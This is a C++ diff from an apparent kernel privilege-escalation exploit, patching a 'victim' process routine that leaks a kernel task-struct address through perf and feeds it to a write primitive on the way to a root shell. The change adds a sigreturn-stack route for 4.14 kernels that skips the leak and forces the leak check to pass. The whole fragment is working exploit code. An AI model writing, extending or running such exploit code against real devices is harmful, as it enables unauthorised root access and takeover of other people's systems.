@@ -7,6 +7,8 @@
 #include "session/victim_process.hpp"
 
 #include "attack/ops.hpp"
+#include "route/route_api.hpp"
+#include "session/exploit_session.hpp"
 #include "support/native_resource.hpp"
 
 #include <array>
@@ -42,17 +44,30 @@ namespace lsprivilege::session::victim {
                                           * root shell / ksud chain */
         prctl(PR_SET_NAME, "ghostleaf_0123456789");
         /* a real leak reproduces, a fluke vote winner does not. w2 writes to
-     * this address, so two runs must agree or the leak is discarded. */
-        uintptr_t my_task = attack::perf_find_task();
+     * this address, so two runs must agree or the leak is discarded. The
+     * 4.14 route uses the x19/64-byte-aligned leak; the 5.x routes keep the
+     * loose register vote. */
+        const bool sigreturn_route =
+                session::g_exploit_session.profile.route() ==
+                profile::RouteKind::SigreturnStack;
+        uintptr_t my_task = 0;
+        if (sigreturn_route) {
+            /* The backend finds this task through init_task.tasks; the leak
+             * here is not the authority for the 4.14 route. */
+            my_task = 1;
+        } else {
+            my_task = attack::perf_find_task();
+        }
         int32_t leak_agreed = 0;
-        for (int32_t i = 0; i < 2 && my_task; i++) {
-            uintptr_t again = attack::perf_find_task();
+        for (int32_t i = 0; i < 2 && my_task && !sigreturn_route; i++) {
+            const uintptr_t again = attack::perf_find_task();
             if (again == my_task) {
                 leak_agreed = 1;
                 break;
             }
             my_task = again;
         }
+        if (sigreturn_route) leak_agreed = 1;
         if (!leak_agreed) my_task = 0;
         write(p.task_write.get(), &my_task, sizeof(my_task));
         p.task_write.reset();
